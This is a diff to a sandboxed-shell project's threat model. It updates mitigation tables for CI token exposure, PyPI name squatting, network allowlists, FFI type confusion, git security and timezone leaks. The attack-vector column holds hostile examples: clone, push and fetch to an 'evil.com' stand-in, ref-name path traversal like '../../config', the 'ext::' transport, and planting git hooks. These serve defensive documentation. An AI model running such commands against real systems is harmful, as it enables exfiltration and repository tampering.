@@ -563,6 +563,7 @@ registered non-shell builtin runs that builtin on the script path (same sandbox 
 | TM-INF-033 | `time` becomes a high-resolution host timing oracle or exposes host-process metrics | Untrusted scripts repeatedly measure small operations or request GNU CPU/RSS fields to infer co-tenant and host behavior | Monotonic elapsed time follows Bashkit's portable/virtual clock; the Hardened profile floors elapsed values into 100 ms buckets; CPU, RSS, and other host-process fields deterministically report `unavailable`; verbose output includes only Bashkit-owned counters | **MITIGATED** |
 | TM-INF-034 | Checkout token readable by untrusted CI code outside `ci.yml` | `actions/checkout` writes the job's `GITHUB_TOKEN` into `.git/config` as `http.<host>.extraheader` unless `persist-credentials: false` is set. Only `ci.yml` set it, so the pull-request-triggered `js.yml`, `python.yml`, `coverage.yml` and `site.yml` handed a live repository credential to fork-authored code (dependency `build.rs`, npm lifecycle scripts, pytest, `pnpm build`) running in the same job, and the release-time build/test jobs of `publish-js.yml`, `publish-python.yml` and `publish-wasm.yml` did the same for artifact builds. `release.yml` additionally inherited the repository default permissions rather than declaring its own | Every checkout that does not back an authenticated `git`/`gh` call now sets `persist-credentials: false`; the credential survives only in the eight tag-verification, source-verification and release jobs that push or fetch with it, all of which run from `main`-reachable refs and execute no PR-authored code. `release.yml` declares a top-level `permissions: contents: read` so the job's `contents`/`actions` write scopes stay opt-in. The rule is derived, not allowlisted: `scripts/tests/test_ci_supply_chain.py` fails any job that persists the token without running `git`/`gh`, and any job at all in a pull-request-triggered workflow that persists it | **FIXED** |
 | TM-INF-036 | Lazy filesystem callback errors leak host details | A `FileSystem.lazy()` callback throws with a stack or host path, and the message reaches script stderr | The TS dispatcher sends only `error.message`, strips path-like and IPv4 segments and caps it at 256 chars (same rules as TM-INF-028); native TSFN failures surface as a generic `lazy filesystem callback failed`. Rust `LazyProvider` errors reach stderr unchanged; the trait documentation requires providers to keep host details out of them. Hostnames, IPv6 and credentials in messages pass through, so the embedder must keep secrets out of error text. An error with a known errno `code` shows only the fixed text of that errno; `FileSystem.host()` in Node uses the same dispatcher code. Python `FileSystem.host()` never shows the text of an exception: an `OSError` gives the fixed text of its errno, and of any other exception the script sees the class name, while the host gets it through `sys.unraisablehook`. Regressions: `lazy: callback errors are sanitized`, `test_errors_never_show_the_text_of_the_exception` | **MITIGATED** (embedder keeps secrets out of messages) |
+| TM-INF-037 | Unclaimed add-on name on PyPI | A published `bashkit` has the extra `llm = ["bashkit-llm"]` before that project exists; a stranger creates it, and `pip install "bashkit[llm]"` runs their code | `publish-python.yml` removes the extras, and `release.yml` does not start `publish-add-ons.yml`, until the repository variable `PUBLISH_ADD_ONS` is `true`, which is set after the names are ours ([Release Process](../operations/release-process.md#add-on-packages)). npm names are in our scope. Test: `test_release_workflow.py` | **MITIGATED** |
 
 **Release compiler credentials**: `publish.yml` verifies each crate using
 `cargo publish --dry-run` without registry credentials, then runs a separate
@@ -1097,6 +1098,7 @@ matches literal host strings exactly, never resolved IPs; no DNS lookup.
 | TM-NET-035 | Bot-auth signature header smuggling, uncanonicalized `@target-uri`, and duplicate-header credential placeholder bypass | Scripts pass caller `Signature`/`Signature-Input`/`Signature-Agent` headers alongside RFC 9421 signing, pass fragments/userinfo in `@target-uri`, or send duplicate `Authorization` headers to bypass the single-occurrence placeholder guard | Strip caller `signature`, `signature-input`, and `signature-agent` headers when bot-auth is enabled; strip fragment and userinfo before signing `@target-uri` with saturating expiry; count credential placeholder occurrences across all matching headers in the request before substituting. Regressions: `test_bot_auth_strips_caller_signature_headers`, `test_placeholder_refused_across_duplicate_headers` | **MITIGATED** |
 | TM-NET-036 | Java binding: rebind between the JDK transport's check and its connect | An allowed host name resolves to a public IP for `JdkHttpTransport`'s check, then to a private one when `java.net.http` resolves it again to connect | The guest's allowlist refuses private literal IPs before and after hooks; `JdkHttpTransport` resolves the host and refuses every private address with `is_private_ip`'s ranges (`NetworkTest.privateIpsMatchBashkit` runs one table through both). `java.net.http` has no resolver hook, so the connect-time lookup can't be pinned: embedders that need it pass an `HttpTransport` whose client filters addresses at connect time (OkHttp `Dns`, Apache HttpClient `DnsResolver`) or constrain egress below the JVM | **PARTIAL** |
 | TM-NET-038 | Bundled roots override the host's trust decision | A host narrows or empties its certificate store, and the client trusts the bundled Mozilla roots instead | The system store is used whenever it has any certificate. Bundled roots apply only on Linux when the default locations hold none; a store named by `SSL_CERT_FILE`/`SSL_CERT_DIR` that yields nothing is an error (`network/bundled_roots.rs`). Emptying the default locations does not disable HTTPS: use the URL allowlist, which applies either way | **MITIGATED** |
+| TM-NET-039 | Command callbacks skip the allowlist | A script gives a URL to a command written in Python or JavaScript, which opens it with `requests` or `fetch`: no allowlist, no block on private addresses | `ctx.http` gives callbacks the client of their shell, with allowlist, credentials, hooks and limits, and without following redirects; it is null in a shell without `network`. `ctx.fetch` in Node stays the global `fetch` and the docs say so. A callback is host code and can still use any other client. Tests: `test_callback_http.py`, `callback-http.spec.ts` | **MITIGATED** (caller) |
 | TM-NET-040 | Recorded HTTPS traffic is decrypted later | An observer stores the traffic of `curl`/`wget` and breaks the elliptic-curve key exchange when that becomes possible | The default backend `aws-lc-rs` offers the hybrid X25519MLKEM768 key exchange first, and wins when `ring` is enabled too. A server without it negotiates a curve, and builds with only `ring`, or with a provider that the embedder installed, offer what that provider has. Tested via `threat_https_offers_post_quantum_key_exchange_first` | **MITIGATED** (where the server supports it) |
 
 **Current Risk**: LOW - Multiple mitigations in place
@@ -1305,6 +1307,7 @@ prevents unbounded native VM threads and Tokio-worker starvation (TM-TS-028).
 | TM-INT-012 | C runtime callbacks outlive execution or reenter a locked interpreter | Delayed foreign replies target a later request; callbacks block on their own handle or expose borrowed storage | Owned call handles, copied bounded JSON, one-shot responses and revocable execution leases reject late replies; blocking callback reentry and concurrent calls on callback-enabled handles return BUSY. Hosts must keep code/user_data alive, free each call once, and never race destructors or unwind through C. Tests: `crates/bashkit-capi/tests/runtime_functions.rs` | **MITIGATED** |
 | TM-INT-013 | Interop FFI type confusion, invalid pointer/length UB, or C ABI unwind | Untrusted JS `External` passed to `FileSystem.fromExternal()`, oversized or misaligned FFI slices/pointers, or Rust panic unwinding across `bashkit::interop::fs` `extern "C"` callbacks | Node N-API filesystem `External`s are tagged with `BASHKIT_FS_ABI_NAPI_TYPE_TAG` via `napi_type_tag_object` / `napi_check_object_type_tag`; Python `from_capsule` checks pointer alignment; `interop::fs` validates alignment and `<= isize::MAX` slice lengths, ties borrowed slice lifetimes to their descriptor, frees partial dir-entry buffers on error, and wraps every exported `extern "C"` entrypoint in `catch_unwind`. Regressions: `interop::fs::tests::rejects_oversized_slice_lengths_and_misaligned_pointers`, `vfs.spec.ts` | **MITIGATED** |
 | TM-INT-014 | Java callback or guest trap leaves the instance mid-call | A Java hook, command or `HttpTransport` throws or returns `null`, or Bashkit traps (panic, stack exhaustion), and the failure unwinds through the Wasm instance | Callback failures become a cancel or a transport error; a hook's exception reaches the script only as the fixed reason `hook failed` (logged on the host), and a command's only as `name: command failed`; an undecodable hook request cancels its event; a missing transport answers `denied`. Anything still unwinding, every trap, and any failed read or write of guest memory marks the `Bash` aborted (flag set before the panic text is read) so later calls throw `IllegalStateException` (`HookTest`, `CommandTest.aFailureShowsNoDetails`, `NetworkTest.brokenTransportsFailTheRequest`, `NetworkTest.missingTransportDeniesWithAStableMessage`, `BashTest.aTrapAbortsTheShell`) | **MITIGATED** |
+| TM-INT-015 | Add-on command handle type confusion, or a failure that crosses two copies of bashkit | A value that is no command handle passed in `commands`, a handle of another interface version, a panic in the add-on, or a call that arrives after the command ended | Python accepts only a capsule named `bashkit.Command.v1`, Node only an `External` with `BASHKIT_COMMAND_ABI_NAPI_TYPE_TAG`. `interop::command` checks version, pointers and lengths, wraps every `extern "C"` entry point in `catch_unwind`, frees memory on the side that allocated it, and answers calls after the end of a command with `Cancelled`. An add-on is host code: the checks are for shape, not for intent. Tests: `command_interop.rs`, `test_add_on_commands.py`, `interop.spec.mts` | **MITIGATED** |
 
 **Current Risk**: LOW. Implementation: `interpreter/mod.rs` wraps every builtin call in
 `AssertUnwindSafe(..).catch_unwind()` (TM-INT-001) and converts panics to the sanitized
@@ -1335,53 +1338,56 @@ strftime formats via `StrftimeItems`, rejecting `Item::Error` before `chrono::fo
 
 ### 8. Git Security
 
-Bashkit provides optional virtual git operations via the `git` feature. This section documents
-security threats related to git operations and their mitigations.
+`git` is the crate `bashkit-git` in `contrib/git`: git's own repository format on
+the virtual filesystem, with HTTP(S) through the shell's client. Repositories and
+servers are untrusted. See [The git Command](../integrations/git-command.md).
 
-#### 8.1 Repository Access
-
-| ID | Threat | Attack Vector | Mitigation | Status |
-|----|--------|--------------|------------|--------|
-| TM-GIT-001 | Unauthorized clone | `git clone https://evil.com/repo` | Remote URL allowlist | **MITIGATED** |
-| TM-GIT-002 | Host identity leak | Commit reveals real name/email | Configurable virtual identity | **MITIGATED** |
-| TM-GIT-003 | Host git config access | Read ~/.gitconfig | No host filesystem access | **MITIGATED** |
-| TM-GIT-004 | Credential theft | Access git credential store | No host filesystem access | **MITIGATED** |
-| TM-GIT-005 | Repository escape | `git clone` outside VFS | All paths in VFS; a local clone source (`PATH`, `file://PATH`) resolves in the VFS and is copied with the budgeted `cp -R` walker, bounded by FS limits | **MITIGATED** |
-
-**Current Risk**: LOW. Implementation: `git/client.rs`, author identity (`[user]` name/email)
-is built from configurable `self.config` values, never read from host `~/.gitconfig` (TM-GIT-002).
-
-#### 8.2 Git-specific DoS
+#### 8.1 Host and Network Access
 
 | ID | Threat | Attack Vector | Mitigation | Status |
 |----|--------|--------------|------------|--------|
-| TM-GIT-006 | Large repo clone | Clone huge repository | Budgeted local copy under VFS limits. Virtual remotes download no objects | **MITIGATED** |
+| TM-GIT-001 | Unauthorized clone | `git clone https://evil.com/repo` | Every request goes through the shell's `HttpClient`, with its allowlist and private address checks | **MITIGATED** |
+| TM-GIT-002 | Host identity leak | Commit reveals the name or email of the host's user | Identity comes from the script or `Git::author`, else it is an error | **MITIGATED** |
+| TM-GIT-003 | Host git config access | Read ~/.gitconfig | All files through the VFS; `$HOME` is the shell's | **MITIGATED** |
+| TM-GIT-004 | Credential theft | Read the host's credential store | Same. Hosts add secrets with credential injection, outside the script's reach | **MITIGATED** |
+| TM-GIT-005 | Repository escape | `git clone` outside VFS | All paths in VFS | **MITIGATED** |
+| TM-GIT-010 | Push to unauthorized remote | `git push https://evil.com` | As TM-GIT-001 | **MITIGATED** |
+| TM-GIT-011 | Fetch from unauthorized remote | `git fetch https://evil.com` | As TM-GIT-001; also for each redirect | **MITIGATED** |
+| TM-GIT-012 | SSH key access | Use host SSH keys | No SSH transport | **MITIGATED** |
+| TM-GIT-013 | Git protocol bypass | `git://`, `ext::` | No other transports; `ext::` is refused | **MITIGATED** |
+| TM-GIT-024 | A password goes to another server | A redirect to a host of the attacker | Passwords and cookies are dropped when scheme, host or port change. Test: `contrib/git/tests/http.rs::passwords_and_redirects` | **MITIGATED** |
+| TM-GIT-027 | Host git runs what a script left | A script with a writable mount of a host repository sets `.git/hooks/*` or `core.fsmonitor` in `.git/config`; git on the host runs it later | A writable mount gives these files away, with or without this command. Guides say to give untrusted scripts a clone of their own, or a read-only mount | **CALLER RISK** |
+
+#### 8.2 Resources
+
+| ID | Threat | Attack Vector | Mitigation | Status |
+|----|--------|--------------|------------|--------|
+| TM-GIT-006 | Large repo clone | Clone huge repository | `HttpLimits::max_response_bytes`, FS limits, timeout | **MITIGATED** |
 | TM-GIT-007 | Many git objects | Create millions of git objects | `max_file_count` FS limit | **MITIGATED** |
-| TM-GIT-008 | Deep history | Very long commit history | Log limit parameter | **MITIGATED** |
-| TM-GIT-009 | Large pack files | Huge .git/objects/pack | `max_file_size` FS limit | **MITIGATED** |
+| TM-GIT-008 | Deep history | Very long commit history | Every commit read is a step of the work budget; output limit | **MITIGATED** |
+| TM-GIT-009 | Large pack files | Huge .git/objects/pack | `max_file_size` FS limit; packs are read in parts | **MITIGATED** |
+| TM-GIT-017 | Compression bomb | An object or a chain of deltas that unfolds to gigabytes | The size is known from the header and checked against `max_object_bytes` first, inflating stops there, chains are bounded, and all kept bytes are leased. Test: `contrib/git/tests/hostile.rs::sizes_that_lie` | **MITIGATED** |
+| TM-GIT-019 | Pattern blowup | `.gitignore` with many `*`, regular expressions | Linear memory and at most pattern times text steps; the `regex` crate | **MITIGATED** |
+| TM-GIT-025 | Work without end | A tree that contains itself many times over, a large diff | Every loop over repository data charges work, notices the deadline and yields to other tenants. Tests: `contrib/git/tests/limits.rs`, `contrib/git/tests/hostile.rs::a_tree_that_unfolds_forever` | **MITIGATED** |
+| TM-GIT-026 | Output blowup by a format | `%<(2000000000)` and the like | A cap on the cells that a format pads. Test: `contrib/git/tests/hostile.rs::patterns_and_formats_that_explode` | **MITIGATED** |
 
-**Current Risk**: LOW - Filesystem limits apply to all git operations
-
-#### 8.3 Virtual remote operations
-
-The Git builtin checks HTTPS URLs against the configured allowlist on
-clone, push, fetch and pull. Even an allowed remote performs no network I/O.
-See `git_remote_security_tests.rs` and `git_integration_tests.rs`.
+#### 8.3 Repository Contents
 
 | ID | Threat | Attack Vector | Mitigation | Status |
 |----|--------|--------------|------------|--------|
-| TM-GIT-010 | Push to unauthorized remote | `git push evil.com` | Remote URL allowlist | **MITIGATED** |
-| TM-GIT-011 | Fetch from unauthorized remote | `git fetch evil.com` | Remote URL allowlist | **MITIGATED** |
-| TM-GIT-012 | SSH key access | Use host SSH keys | HTTPS only (no SSH) | **MITIGATED** |
-| TM-GIT-013 | Git protocol bypass | Use git:// protocol | HTTPS only | **MITIGATED** |
-| TM-GIT-014 | Branch name path injection | `branch_create(name="../../config")` overwrites `.git/config` via `Path::join()` | `git/client.rs::validate_ref_name` rejects refs containing `..`, leading `/`, control chars, or other path-injection patterns before any `Path::join` | **MITIGATED** |
-| TM-GIT-015 | Terminal-escape/control-char injection via stored git metadata | Config values, author names, and commit messages are echoed back by `git config`/`git log`; embedded control characters could inject terminal escapes into agent-visible output | Values sanitized to strip control characters on output (`git/client.rs` config read + `format_log`) | **MITIGATED** |
+| TM-GIT-014 | Ref name injection | `git branch ../../config` writes `.git/config` | `refs.rs::valid_name` before a name becomes a path | **MITIGATED** |
+| TM-GIT-015 | Terminal escapes in names and messages | `git log` of a commit with escapes | As real git prints them: messages raw, paths quoted. Text of servers is cleaned. See TM-INJ-008 | **CALLER RISK** |
+| TM-GIT-016 | Destruction of a real repository | A command that is cut off by a limit while it writes | Files are written aside and renamed, objects before references. Tests: `contrib/git/tests/limits.rs::cut_off_anywhere_it_leaves_a_sound_repository`, and the verifier runs real `git fsck` on what this command wrote. Up to 0.26.0 the old builtin wrote its own format into real repositories | **MITIGATED** |
+| TM-GIT-018 | Forged pack from a server | Wrong checksum, wrong names, missing bases | The whole pack is checked before a reference points to it, and names are computed here | **MITIGATED** |
+| TM-GIT-020 | Ref names of a remote that leave the directory | A server advertises `refs/heads/../../config` | Same check as TM-GIT-014. Test: `contrib/git/tests/hostile.rs::names_of_references_stay_inside` | **MITIGATED** |
+| TM-GIT-021 | SHA-1 collision | Two objects of one name | `sha1-checked` detects the known attacks, as git does | **MITIGATED** |
+| TM-GIT-022 | Files outside of the working tree | Entries `..`, `.git`, `.GIT`, `git~1`, or a file below a symbolic link; the same in patches and in the index | `index.rs::safe_path` for every entry; writes never pass through a link. Tests: `contrib/git/tests/hostile.rs::names_that_lead_out_of_the_tree`, `links_are_not_a_way_out`, `patches_stay_inside` | **MITIGATED** |
+| TM-GIT-023 | Malformed answers of a server | Lengths that lie | Lengths are checked against what arrived; nothing is allocated from one | **MITIGATED** |
 
-**TM-GIT-014**: branch names were used directly in `Path::join()` (`git/client.rs`), so
-`../../config` could overwrite `.git/config` (VFS-confined repo corruption). Fixed by
-`validate_ref_name`, see table.
+Hooks, aliases, editors and credential helpers that a repository names run as
+commands of the shell, in the sandbox. A clone brings no hooks.
 
-**Current Risk**: LOW for remote ops (not yet implemented); MEDIUM for local git name injection
+**Current Risk**: LOW
 
 ---
 
@@ -1612,7 +1618,7 @@ This section maps former vulnerability IDs to the new threat ID scheme and track
 | TM-INF-001 | Env vars may leak secrets | Information disclosure | Document caller responsibility |
 | TM-INJ-008 | Terminal escapes in output | UI manipulation | Document sanitization need |
 | ~~TM-INJ-010~~ | ~~Tar path traversal within VFS~~ | ~~Arbitrary VFS file overwrite~~ | archive.rs rejects entries that don't `starts_with(&extract_base)` (**FIXED**) |
-| ~~TM-GIT-014~~ | ~~Git branch name path injection~~ | ~~VFS git repo corruption~~ | `validate_ref_name` in `git/client.rs` (**FIXED**) |
+| ~~TM-GIT-014~~ | ~~Git branch name path injection~~ | ~~VFS git repo corruption~~ | `refs.rs::valid_name` in `contrib/git` (**FIXED**) |
 | TM-INF-014 | Real PID leak via $$ | Host information disclosure | Return virtual PID |
 | ~~TM-INF-015~~ | ~~URL credentials in error messages~~ | ~~Credential leak~~ | `network/allowlist.rs::redact_url` (**FIXED**) |
 | TM-INF-016 | Internal state in error messages | Info leak (paths, IPs, TLS) | Consistent Display format |
@@ -1649,7 +1655,7 @@ This section maps former vulnerability IDs to the new threat ID scheme and track
 | ~~TM-INJ-015~~ | ~~`export` bypasses `is_internal_variable()`~~ | ~~Internal prefix injection via export~~ | ~~Add `is_internal_variable()` check~~ (**FIXED**) |
 | ~~TM-INJ-016~~ | ~~`_ARRAY_READ_` prefix not in `is_internal_variable()`~~ | ~~Arbitrary array creation/overwrite via marker injection~~ | ~~Add `_ARRAY_READ_` prefix to `is_internal_variable()`~~ (**FIXED**) |
 | TM-INF-017 | `set` and `declare -p` leak internal markers | Internal state disclosure (_NAMEREF_, _READONLY_, _UPPER_, _LOWER_) | Filter hidden names from output (verified by `security_audit_pocs::internal_variable_leak`, **MITIGATED**) |
-| TM-INF-018 | Scripts see the host's clock or timezone | Timezone fingerprinting, timing correlation | `date` consults only virtual `ctx.env["TZ"]`: unset, empty, invalid, POSIX-rule, and path-style values resolve to UTC; valid static IANA zones select parsing/display rules (from `jiff-tzdb`, compiled into the binary), and `-u` displays UTC. Timezone-naive `touch -t` stamps, `ls -l` and `uptime` use the same `TZ`, never the host's zone. The CPython guest has no zones: its C library and `zoneinfo` ask the host imports `bashkit.tz_*`, which answer from the same code and the compiled-in data (#3304), and without `TZ` it is UTC. printf `%(fmt)T` shares `date`'s clock and `TZ` policy (`Date::strftime`), so it cannot bypass either. jq's `localtime`, `strflocaltime` and `now` use both as well (`builtins/jq/time.rs`); jaq-std would read the host's. File times, `git`, history, `touch`, `python3` on CPython, MCP mounts and SQLite read the same `SandboxClock` (`time_compat/sandbox_clock.rs`), reached as `Context::clock()`; SQLite's functions and `CURRENT_*` go through `builtins/sqlite/clock.rs`. A filesystem that the host supplies keeps its own times. `fixed_epoch(N)` freezes the instant; `epoch_offset(N)` shifts the real clock (mutually exclusive, last call wins). Without the `tzdata` feature there is no IANA database, so `date` reports that it cannot honour a named zone and exits 1 rather than silently formatting in UTC; the diagnostic omits the `TZ` value, which may itself be path-shaped. The fail-closed direction is unchanged in both builds: host timezone state is never consulted. Regression/security coverage: `date_timezone_tests`, `date_timezone_no_tzdata_tests`, `cpython_timezone_tests`, GNU-date differentials, `fileops.test::touch_t_sets_file_mtime`, `tm_inf_018_date`, `sandbox_clock_tests`, and `host_state_isolation_tests`, which runs the spec cases on two simulated hosts and scans the source for clock and environment reads. | **MITIGATED** |
+| TM-INF-018 | Scripts see the host's clock or timezone | Timezone fingerprinting, timing correlation | `date` consults only virtual `ctx.env["TZ"]`: unset, empty, invalid, and path-style values resolve to UTC; valid static IANA zones select parsing/display rules (from `jiff-tzdb`, compiled into the binary), and so do POSIX rules, which are complete in themselves (without the dates of daylight saving time a fixed default holds, never the host's `posixrules`), and `-u` displays UTC. Timezone-naive `touch -t` stamps, `ls -l`, `stat` and `uptime` use the same `TZ`, never the host's zone. The CPython guest has no zones: its C library and `zoneinfo` ask the host imports `bashkit.tz_*`, which answer from the same code and the compiled-in data (#3304), and without `TZ` it is UTC. printf `%(fmt)T` shares `date`'s clock and `TZ` policy (`Date::strftime`), so it cannot bypass either. jq's `localtime`, `strflocaltime` and `now` use both as well (`builtins/jq/time.rs`); jaq-std would read the host's. File times, `git`, history, `touch`, `python3` on CPython, MCP mounts and SQLite read the same `SandboxClock` (`time_compat/sandbox_clock.rs`), reached as `Context::clock()`; SQLite's functions and `CURRENT_*` go through `builtins/sqlite/clock.rs`. A filesystem that the host supplies keeps its own times. `fixed_epoch(N)` freezes the instant; `epoch_offset(N)` shifts the real clock (mutually exclusive, last call wins). Without the `tzdata` feature there is no IANA database, so `date` reports that it cannot honour a named zone and exits 1 rather than silently formatting in UTC; the diagnostic omits the `TZ` value, which may itself be path-shaped. The fail-closed direction is unchanged in both builds: host timezone state is never consulted. Regression/security coverage: `date_timezone_tests`, `date_timezone_no_tzdata_tests`, `cpython_timezone_tests`, GNU-date differentials, `fileops.test::touch_t_sets_file_mtime`, `tm_inf_018_date`, `sandbox_clock_tests`, and `host_state_isolation_tests`, which runs the spec cases on two simulated hosts and scans the source for clock and environment reads. | **MITIGATED** |
 | ~~TM-DOS-041~~ | ~~Brace expansion `{N..M}` unbounded range~~ | ~~OOM via `{1..999999999}`~~ | `MAX_STATIC_BRACE_RANGE = 100_000` parser-time check (`parser/budget.rs`, `BraceRangeTooLarge`); the runtime check uses the same 100,000 cap and fails the execution; it treated ranges over 10,000 as literal text (#3201) (**FIXED**) |
 | ~~TM-DOS-042~~ | ~~Brace expansion combinatorial explosion~~ | ~~OOM/stack overflow via `{1..100}{1..100}{1..100}` (1M strings) or `{a,b}{a,b}...` (deep recursion)~~ | `expand_braces` caps total emitted strings (`MAX_BRACE_EXPANSION_TOTAL = 100_000`). The count cap alone was insufficient for comma-lists: it is only charged on recursion *return*, so the first DFS path descended one frame per group with the count still zero and stack-overflowed. Now also bounds recursion depth and cumulative output bytes (`MAX_EXPANSION_RESULT_BYTES`) and exceeding any of them fails the execution, with no partial result (**FIXED**) |
 | ~~TM-DOS-043~~ | ~~Arithmetic overflow in side-effect evaluation~~ | ~~Panic (DoS) in debug mode via `((x+=1))` or boundary `++`/`--`~~ | ~~Use wrapping arithmetic for every side-effect operation~~ (**FIXED**) |
@@ -1817,7 +1823,7 @@ storage; a custom backend's reported read size remains a trusted contract.
 | ExtGlob depth limit | TM-DOS-031 | Depth parameter in `glob_match_impl` (`interpreter/glob.rs:162,324`) | **MITIGATED** |
 | Python wrapper input sanitization | TM-PY-023, TM-PY-024 | `shlex.quote()` on every interpolated path; per-call random heredoc delimiter via `secrets.token_hex(8)` | **MITIGATED** |
 | Tar path validation | TM-INJ-010 | Resolved-path check + `starts_with(&extract_base)` in `archive.rs` | **MITIGATED** |
-| Git branch name validation | TM-GIT-014 | `validate_ref_name` rejects `..`, control chars, leading `/`, trailing `.lock` | **MITIGATED** |
+| Git branch name validation | TM-GIT-014 | `refs.rs::valid_name` in `contrib/git` rejects `..`, control chars, leading `/`, trailing `.lock` | **MITIGATED** |
 | GIL release in execute_sync | TM-PY-025 | `Python::allow_threads()` around every `rt.block_on` in `bashkit-python/src/lib.rs` | **MITIGATED** |
 | TOCTOU fix in append_file | TM-DOS-034 | Single write lock for read-check-write | **DONE** |
 | OverlayFs combined limit accounting | TM-DOS-035, TM-DOS-036 | Use combined usage for limit checks, subtract overrides | **MITIGATED** |
@@ -1845,7 +1851,7 @@ storage; a custom backend's reported read size remains a trusted contract.
 | OverlayFs symlink limit bypass | TM-DOS-045 | `check_write_limits()` + `validate_path()` in `symlink()` | **MITIGATED** |
 | MountableFs path validation gap | TM-DOS-046 | `validate_path()` in all MountableFs methods | **MITIGATED** |
 | VFS copy/rename semantic bugs | TM-DOS-047, TM-DOS-048 | Fix limit check in copy(), type check in rename() | **MITIGATED** |
-| Date time info leak | TM-INF-018 | Closed UTC timezone default + sandbox-only IANA `TZ`; `fixed_epoch` / `epoch_offset` for clock virtualization | **MITIGATED** |
+| Date time info leak | TM-INF-018 | Closed UTC timezone default + sandbox-only `TZ` (IANA zone or POSIX rule); `fixed_epoch` / `epoch_offset` for clock virtualization | **MITIGATED** |
 | Python BashTool.reset() drops limits | TM-PY-028 | `BashTool::reset` rebuilds via `replace_live_bash_with_builder` matching `PyBash::reset` | **MITIGATED** |
 | yq parser/evaluator/output limits | TM-DOS-101 | Pre-deserialization alias rejection, serde_norway depth 128, Bashkit depth 100, 4096 documents, aggregate budget, shared jaq controls, final rendered-output cap | **MITIGATED** |
 | Template engine depth limit | TM-DOS-052 | `depth` parameter on `render_template_inner` with `MAX_TEMPLATE_DEPTH = 100` | **MITIGATED** |
